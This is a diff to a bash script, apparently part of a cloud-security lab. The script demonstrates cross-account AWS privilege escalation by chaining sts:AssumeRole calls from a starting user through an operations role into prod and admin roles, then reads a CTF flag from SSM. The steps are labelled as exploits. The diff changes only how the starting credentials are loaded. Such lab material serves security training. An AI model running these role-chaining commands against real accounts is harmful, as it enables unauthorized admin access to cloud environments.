@@ -50,7 +50,16 @@ if [ -z "$READONLY_ACCESS_KEY" ] || [ "$READONLY_ACCESS_KEY" == "null" ]; then
 fi
 
 echo "ReadOnly Key ID: ${READONLY_ACCESS_KEY:0:10}..."
+MODULE_OUTPUT=$(terraform output -json 2>/dev/null | jq -r '.cross_account_ops_to_prod_one_hop_simple_role_assumption.value // empty')
+STARTING_ACCESS_KEY_ID=$(echo "$MODULE_OUTPUT" | jq -r '.starting_user_access_key_id')
+STARTING_SECRET_ACCESS_KEY=$(echo "$MODULE_OUTPUT" | jq -r '.starting_user_secret_access_key')
+OPS_ROLE_ARN=$(echo "$MODULE_OUTPUT" | jq -r '.ops_role_arn')
 cd - > /dev/null
+
+if [ -z "$STARTING_ACCESS_KEY_ID" ] || [ "$STARTING_ACCESS_KEY_ID" == "null" ]; then
+    echo -e "${RED}Error: Could not find starting user credentials in terraform output${NC}"
+    exit 1
+fi
 
 # Credential switching helpers
 use_readonly_creds() {
@@ -66,9 +75,9 @@ source "$SCRIPT_DIR/../../../../../../../scripts/lib/demo_permissions.sh"
 # Restrict helpful permissions during validation run
 restrict_helpful_permissions "$SCRIPT_DIR/scenario.yaml"
 setup_demo_restriction_trap "$SCRIPT_DIR/scenario.yaml"
-use_starting_profile() {
-    unset AWS_ACCESS_KEY_ID
-    unset AWS_SECRET_ACCESS_KEY
+use_starting_creds() {
+    export AWS_ACCESS_KEY_ID="$STARTING_ACCESS_KEY_ID"
+    export AWS_SECRET_ACCESS_KEY="$STARTING_SECRET_ACCESS_KEY"
     unset AWS_SESSION_TOKEN
 }
 
@@ -77,12 +86,12 @@ echo ""
 
 # --- Configuration ---
 # [OBSERVATION] Step 0: Get account IDs using profiles and readonly creds
-OPS_ACCOUNT_ID=$(aws sts get-caller-identity --profile pl-pathfinding-starting-user-operations --query Account --output text)
+use_starting_creds
+OPS_ACCOUNT_ID=$(aws sts get-caller-identity --query Account --output text)
 use_readonly_creds
 PROD_ACCOUNT_ID=$(aws sts get-caller-identity --query Account --output text)
 
-OPS_STARTING_USER_PROFILE="pl-pathfinding-starting-user-operations"
-OPS_ROLE_NAME="pl-x-account-ops-role-with-assume-role-star"
+OPS_ROLE_NAME="$(echo "$OPS_ROLE_ARN" | cut -d'/' -f2 | sed 's|role/||')"
 PROD_ROLE_1_NAME="pl-x-account-prod-role-trusts-operations"
 PROD_ROLE_2_NAME="pl-x-account-prod-admin-role-trusts-operations"
 PROD_ROLE_3_NAME="pl-x-account-prod-admin-role"
@@ -94,12 +103,11 @@ echo ""
 
 # [EXPLOIT] Step 2: Assume Operations Role
 echo -e "${YELLOW}Step 2: Assuming Operations Role with sts:AssumeRole on *${NC}"
-OPS_ROLE_ARN="arn:aws:iam::${OPS_ACCOUNT_ID}:role/${OPS_ROLE_NAME}"
-
 echo "Operations Role ARN: $OPS_ROLE_ARN"
 echo "Assuming operations role..."
-show_attack_cmd "Attacker" "aws sts assume-role --role-arn "$OPS_ROLE_ARN" --role-session-name "ops-role-demo" --profile "$OPS_STARTING_USER_PROFILE""
-OPS_ASSUME_OUTPUT=$(aws sts assume-role --role-arn "$OPS_ROLE_ARN" --role-session-name "ops-role-demo" --profile "$OPS_STARTING_USER_PROFILE")
+show_attack_cmd "Attacker" "aws sts assume-role --role-arn "$OPS_ROLE_ARN" --role-session-name "ops-role-demo""
+use_starting_creds
+OPS_ASSUME_OUTPUT=$(aws sts assume-role --role-arn "$OPS_ROLE_ARN" --role-session-name "ops-role-demo")
 export AWS_ACCESS_KEY_ID=$(echo "$OPS_ASSUME_OUTPUT" | jq -r '.Credentials.AccessKeyId')
 export AWS_SECRET_ACCESS_KEY=$(echo "$OPS_ASSUME_OUTPUT" | jq -r '.Credentials.SecretAccessKey')
 export AWS_SESSION_TOKEN=$(echo "$OPS_ASSUME_OUTPUT" | jq -r '.Credentials.SessionToken')
@@ -155,7 +163,8 @@ unset AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN
 # [EXPLOIT] Step 6: Assume Prod Role 2 via re-assumed operations role
 echo -e "${YELLOW}Step 6: Assuming Prod Role 2 (Another SecurityAudit role)${NC}"
 # Re-assume operations role
-OPS_ASSUME_OUTPUT_2=$(aws sts assume-role --role-arn "$OPS_ROLE_ARN" --role-session-name "ops-role-demo-2" --profile "$OPS_STARTING_USER_PROFILE")
+use_starting_creds
+OPS_ASSUME_OUTPUT_2=$(aws sts assume-role --role-arn "$OPS_ROLE_ARN" --role-session-name "ops-role-demo-2")
 export AWS_ACCESS_KEY_ID=$(echo "$OPS_ASSUME_OUTPUT_2" | jq -r '.Credentials.AccessKeyId')
 export AWS_SECRET_ACCESS_KEY=$(echo "$OPS_ASSUME_OUTPUT_2" | jq -r '.Credentials.SecretAccessKey')
 export AWS_SESSION_TOKEN=$(echo "$OPS_ASSUME_OUTPUT_2" | jq -r '.Credentials.SessionToken')
@@ -193,7 +202,8 @@ unset AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN
 # [EXPLOIT] Step 8: Demonstrate dangerous sts:AssumeRole on * - assume a third prod role
 echo -e "${YELLOW}Step 8: Demonstrating Dangerous sts:AssumeRole on *${NC}"
 # Re-assume operations role
-OPS_ASSUME_OUTPUT_3=$(aws sts assume-role --role-arn "$OPS_ROLE_ARN" --role-session-name "ops-role-demo-3" --profile "$OPS_STARTING_USER_PROFILE")
+use_starting_creds
+OPS_ASSUME_OUTPUT_3=$(aws sts assume-role --role-arn "$OPS_ROLE_ARN" --role-session-name "ops-role-demo-3")
 export AWS_ACCESS_KEY_ID=$(echo "$OPS_ASSUME_OUTPUT_3" | jq -r '.Credentials.AccessKeyId')
 export AWS_SECRET_ACCESS_KEY=$(echo "$OPS_ASSUME_OUTPUT_3" | jq -r '.Credentials.SecretAccessKey')
 export AWS_SESSION_TOKEN=$(echo "$OPS_ASSUME_OUTPUT_3" | jq -r '.Credentials.SessionToken')
@@ -239,7 +249,8 @@ unset AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN
 # Re-assume the ops role and then the admin prod target role to read the flag from SSM.
 echo -e "${YELLOW}Step 10: Capturing CTF flag from SSM Parameter Store${NC}"
 echo "Re-assuming operations role to reach the admin prod target role..."
-OPS_ASSUME_OUTPUT_FLAG=$(aws sts assume-role --role-arn "$OPS_ROLE_ARN" --role-session-name "ops-role-flag" --profile "$OPS_STARTING_USER_PROFILE")
+use_starting_creds
+OPS_ASSUME_OUTPUT_FLAG=$(aws sts assume-role --role-arn "$OPS_ROLE_ARN" --role-session-name "ops-role-flag")
 export AWS_ACCESS_KEY_ID=$(echo "$OPS_ASSUME_OUTPUT_FLAG" | jq -r '.Credentials.AccessKeyId')
 export AWS_SECRET_ACCESS_KEY=$(echo "$OPS_ASSUME_OUTPUT_FLAG" | jq -r '.Credentials.SecretAccessKey')
 export AWS_SESSION_TOKEN=$(echo "$OPS_ASSUME_OUTPUT_FLAG" | jq -r '.Credentials.SessionToken')
